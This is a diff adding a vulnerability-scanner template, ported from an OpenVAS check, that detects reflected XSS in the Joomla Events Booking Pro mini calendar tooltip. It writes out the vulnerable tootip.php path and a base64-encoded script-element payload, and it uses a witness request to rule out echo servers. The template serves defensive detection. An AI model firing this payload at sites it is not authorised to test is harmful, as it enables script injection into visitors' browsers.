@@ -1,0 +1,107 @@
+# Joomla Events Booking Pro (Joomseller) — reflected XSS through the "info" parameter of the mini calendar tooltip
+#
+# modules/mod_eb_v5_mini_calendar/tmpl/tootip.php of the Events Booking Pro component decodes the base64 JSON "info"
+# parameter and writes its "events" member into the page without encoding, so a script element in it is returned as
+# live markup.
+#
+# Detection (QoD 75, non-intrusive: read-only GET requests). For each of the web root and /joomla:
+#   1. GET {dir}/modules/mod_eb_v5_mini_calendar/tmpl/tootip.php?info=base64({"events":"<script>alert('noctis-<random>')</script>"})
+#      must answer 200, mention "com_events_booking" and carry the script element verbatim.
+#   2. Witness: the same query sent to a random .php page of the same directory must NOT be reflected, so servers
+#      that echo the query of any URL are discarded.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_joomla_events_booking_pro_xss_vuln.nasl (GPL-2.0-only).
+# Improvement over the NVT: a random token instead of a fixed payload, and the echo-server witness.
+uid: 65af7430-55da-4f83-a172-1a8022fe6a9b
+name: "Joomla Events Booking Pro tooltip info parameter reflected XSS"
+description: |
+  Detects the reflected cross-site scripting through the info parameter of the mini calendar tooltip
+  (mod_eb_v5_mini_calendar/tmpl/tootip.php) of the Joomseller Events Booking Pro component for Joomla.
+
+  For the web root and /joomla, the test requests the tooltip page with a base64-encoded JSON info value whose events
+  member is a script element carrying a random token, and reports the vulnerability when the reply is a 200 for an
+  Events Booking Pro page containing that element with its angle brackets unescaped. A second request sends the same
+  query to a random .php page of the same directory; a server that reflects it as well is only echoing the query and is
+  not reported. Nothing is stored on the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [joomla, events-booking-pro, xss, reflected]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "noctis-" + rand_hex(5);
+      let p = "{\"events\":\"<script>alert('" + t + "')</script>\"}";
+      let b = base64_encode(p);
+      let e = str_replace(str_replace(str_replace(b, "+", "%2B"), "/", "%2F"), "=", "%3D");
+      #{ tok: t, w: "noctis" + rand_hex(8), tag: "<script>alert('" + t + "')</script>", q: "info=" + e }
+    store_as: g
+
+  - id: init-xss
+    action: set_var
+    var_name: xss
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/joomla"]
+
+  - id: init-wit
+    action: set_var
+    var_name: wit
+    var_value: {status: 0, body: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/modules/mod_eb_v5_mini_calendar/tmpl/tootip.php?{{g.q}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: xss
+
+  - id: witness
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/modules/mod_eb_v5_mini_calendar/tmpl/{{g.w}}.php?{{g.q}}"
+    condition: 'xss.status == 200 && type_of(xss.body) == "string" && stridx(xss.body, g.tag) >= 0 && stridx(xss.body, "com_events_booking") >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: wit
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'xss.status == 200 && wit.status > 0'
+    code: |
+      let x = if type_of(xss.body) == "string" { xss.body } else { "" };
+      let w = if type_of(wit.body) == "string" { wit.body } else { "" };
+      #{ ok: stridx(x, g.tag) >= 0 && stridx(x, "com_events_booking") >= 0 && stridx(w, g.tag) < 0 }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Joomla Events Booking Pro tooltip info parameter reflected XSS"
+        description: "{{dir}}/tootip.php wrote its info parameter into the page with its markup unescaped (a script element carrying a random token came back verbatim), while the same query sent to a random .php page was not reflected: an attacker can run script in a visitor's browser through a crafted link."
+        remediation: "Update Events Booking Pro to a release that encodes the info parameter of tootip.php."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/modules/mod_eb_v5_mini_calendar/tmpl/tootip.php?info=<base64 of {\"events\":\"<script>alert('noctis-token')</script>\"}> on port {{port}} was reflected with its markup unescaped on an Events Booking Pro page; the same query on a random .php page was not"
+      stop: true
